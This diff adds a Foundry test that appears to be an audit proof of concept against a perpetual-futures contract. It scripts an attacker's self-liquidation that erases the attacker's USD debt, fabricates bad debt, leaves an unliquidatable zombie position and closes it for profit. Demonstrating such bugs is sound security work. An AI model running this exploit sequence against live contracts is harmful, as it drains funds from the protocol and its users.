@@ -1,0 +1,175 @@
+// SPDX-License-Identifier: GPL-3.0-or-later
+pragma solidity 0.8.30;
+
+import {Base} from "../UnitBase.sol";
+import {Perp} from "../../src/Perp.sol";
+import {SafeTransferLib} from "@solady/src/utils/SafeTransferLib.sol";
+import "../../src/libraries/Constants.sol";
+import "../../src/libraries/Errors.sol";
+import "../../src/libraries/Structs.sol";
+import {console2} from "forge-std/console2.sol";
+
+contract MakerFullLiqBadDebt is Base {
+    using SafeTransferLib for address;
+
+    Perp public perp;
+
+    address public immutable ATTACKER = makeAddr("ATTACKER");
+    address public immutable HELPER = makeAddr("HELPER");
+    address public immutable SHORTER = makeAddr("SHORTER");
+
+    // deep, wide maker supplying depth + long capacity
+    int24 public constant H_LOWER = 30000; // ~ $20
+    int24 public constant H_UPPER = 48000; // ~ $121
+    uint128 public constant H_LIQ = 2e9;
+    uint128 public constant H_MARGIN = 20000e6;
+
+    // attacker: narrow range entirely BELOW spot (all currency1 / USD)
+    int24 public constant A_LOWER = 38700; // ~ $47.93
+    int24 public constant A_UPPER = 39090; // ~ $49.83
+    uint128 public constant A_LIQ = 1.4e9;
+    uint128 public constant A_MARGIN = 210e6;
+
+    int256 public STEP = 5e6;
+    uint256 public STEPS = 8;
+    uint256 public helperId;
+    uint256 public attackerId;
+    uint256 public shortId;
+
+    function setUp() public override {
+        super.setUp();
+        perp = Perp(
+            PERP_FACTORY.createPerp(PERP_OWNER, PERP_NAME, PERP_SYMBOL, PERP_TOKEN_URI, modules, EMA_WINDOW, PERP_SALT)
+        );
+
+        deal(USDC, HELPER, H_MARGIN);
+        vm.startPrank(HELPER);
+        USDC.safeApprove(address(perp), type(uint256).max);
+        helperId = perp.openMaker(
+            OpenMakerParams({
+                holder: HELPER,
+                margin: H_MARGIN,
+                tickLower: H_LOWER,
+                tickUpper: H_UPPER,
+                liquidity: H_LIQ,
+                maxAmt0In: MAX_AMT0_IN,
+                maxAmt1In: MAX_AMT1_IN
+            })
+        );
+        vm.stopPrank();
+    }
+
+    function _openAttackerMaker() internal {
+        deal(USDC, ATTACKER, A_MARGIN);
+        vm.startPrank(ATTACKER);
+        USDC.safeApprove(address(perp), type(uint256).max);
+        attackerId = perp.openMaker(
+            OpenMakerParams({
+                holder: ATTACKER,
+                margin: A_MARGIN,
+                tickLower: A_LOWER,
+                tickUpper: A_UPPER,
+                liquidity: A_LIQ,
+                maxAmt0In: MAX_AMT0_IN,
+                maxAmt1In: MAX_AMT1_IN
+            })
+        );
+        vm.stopPrank();
+    }
+
+    uint256 public shorterN;
+
+    function _push(int256 perps) internal {
+        address s2 = address(uint160(0x510000 + shorterN++));
+        uint128 m = uint128(uint256(-perps)) * 60 / 1e6 * 1e6 / 2;
+        deal(USDC, s2, m);
+        vm.startPrank(s2);
+        USDC.safeApprove(address(perp), type(uint256).max);
+        perp.openTaker(OpenTakerParams({holder: s2, margin: m, perpDelta: perps, amt1Limit: MIN_AMT1_OUT}));
+        vm.stopPrank();
+        skip(20 minutes);
+        perp.touch();
+    }
+
+    function _log(string memory tag) internal view {
+        (, , uint256 ammPrice, ) = perp.poolState();
+        console2.log(tag);
+        console2.log("  ammPrice(1e6)", ammPrice * 1e6 / Q96);
+        console2.log("  badDebt", perp.solvencyState().badDebt);
+        console2.log("  insurance", perp.feeFund().insurance);
+        console2.log("  totalMargin", perp.solvencyState().totalMargin);
+    }
+
+    function test_poc_fullMakerLiquidationFabricatesBadDebt() public {
+        _openAttackerMaker();
+
+        Position memory p = position(perp, attackerId);
+        int128 usdLeg = p.delta.amount1();
+        uint256 U = uint256(uint128(-usdLeg));
+        console2.log("USD leg U (borrowed into pool)", U);
+        console2.log("open margin", p.margin);
+
+        // step 2: withdraw down to the 0.9 liq ratio (adjustMaker gates on liqMarginRatio, not initMr)
+        uint128 target = uint128(U * 9 / 10 + 2);
+        int128 w = int128(uint128(p.margin)) - int128(target);
+        console2.log("withdraw W", uint256(uint128(w)));
+        vm.prank(ATTACKER);
+        perp.adjustMaker(
+            AdjustMakerParams({posId: attackerId, marginDelta: -w, liquidityDelta: 0, amt0Limit: 0, amt1Limit: 0})
+        );
+        console2.log("margin after withdraw", position(perp, attackerId).margin);
+        uint256 attackerIn = A_MARGIN - USDC.balanceOf(ATTACKER); // net USDC deposited
+
+        // step 3: price falls below the range (a shorter sells into the book)
+        for (uint256 i = 0; i < STEPS; i++) {
+            _push(-STEP);
+            _log("after push");
+            uint128 lq = makerDetails(perp, attackerId).liquidity;
+            vm.prank(ATTACKER);
+            try perp.liquidateMaker(attackerId, ATTACKER, lq) {
+                console2.log("  LIQUIDATED at step", i);
+                break;
+            } catch {
+                console2.log("  not liquidatable at step", i);
+            }
+        }
+
+        uint128 badDebtBefore = 0;
+        uint128 badDebtAfter = perp.solvencyState().badDebt;
+        _log("after full self-liquidation");
+
+        Position memory z = position(perp, attackerId);
+        console2.log("zombie perp leg (amount0)", uint256(uint128(z.delta.amount0())));
+        console2.log("zombie usd leg (amount1)", z.delta.amount1());
+        console2.log("zombie margin", z.margin);
+        console2.log("badDebt minted", badDebtAfter - badDebtBefore);
+        console2.log("maker liquidity now", makerDetails(perp, attackerId).liquidity);
+
+        assertEq(z.delta.amount1(), 0, "usd debt erased");
+        assertGt(z.delta.amount0(), 0, "perp leg returned free");
+        assertGt(badDebtAfter, badDebtBefore, "bad debt fabricated");
+
+        // step 5: the zero-margin zombie is not liquidatable
+        vm.expectRevert(NotLiquidatable.selector);
+        vm.prank(HELPER);
+        perp.liquidateTaker(attackerId, HELPER, uint128(z.delta.amount0()));
+
+        // step 6: close the zombie taker and collect the proceeds
+        vm.prank(ATTACKER);
+        perp.adjustTaker(
+            AdjustTakerParams({
+                posId: attackerId,
+                marginDelta: 0,
+                perpDelta: -int256(int128(z.delta.amount0())),
+                amt1Limit: 0
+            })
+        );
+        _log("after closing zombie");
+
+        uint256 attackerOut = USDC.balanceOf(ATTACKER);
+        console2.log("attacker deposited (net)", attackerIn);
+        console2.log("attacker final balance", attackerOut);
+        if (attackerOut > attackerIn) console2.log("ABSOLUTE PROFIT", attackerOut - attackerIn);
+        else console2.log("absolute loss", attackerIn - attackerOut);
+    }
+}
